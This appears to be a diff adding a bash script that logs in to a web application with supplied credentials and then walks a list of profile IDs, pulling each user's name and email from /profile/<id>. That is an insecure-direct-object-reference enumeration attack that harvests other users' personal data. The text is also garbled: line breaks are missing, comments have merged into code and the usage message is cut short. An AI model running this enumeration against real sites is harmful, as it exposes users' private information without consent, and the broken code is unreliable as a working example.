@@ -1,0 +1,16 @@
+#!/usr/bin/env bash
+set -euo pipefailif [ "$#" -lt 3 ]; then
+echo "Usage: $0 <base_url>  "
+exit 1
+fiBASE_URL="${1%/}"
+EMAIL="$2"
+PASSWORD="$3"
+COOKIE_JAR="$(mktemp)"cleanup() {
+rm -f "$COOKIE_JAR"
+}
+trap cleanup EXITAuthenticate without following redirect with POSTcurl -s -c "$COOKIE_JAR" -X POST \
+--data-urlencode "email=${EMAIL}" --data-urlencode "password=${PASSWORD}" \
+"${BASE_URL}/login" >/dev/nullCandidate IDs covering early records and hexadecimal valuesIDS=(0 1 2 3 4 5 1a 1b 1c 2a)for id in "${IDS[@]}"; do
+echo "=== ID: ${id} ==="
+curl -s -b "$COOKIE_JAR" "${BASE_URL}/profile/${id}" | grep -E "profile-name|profile-email" -A 1 || true
+done
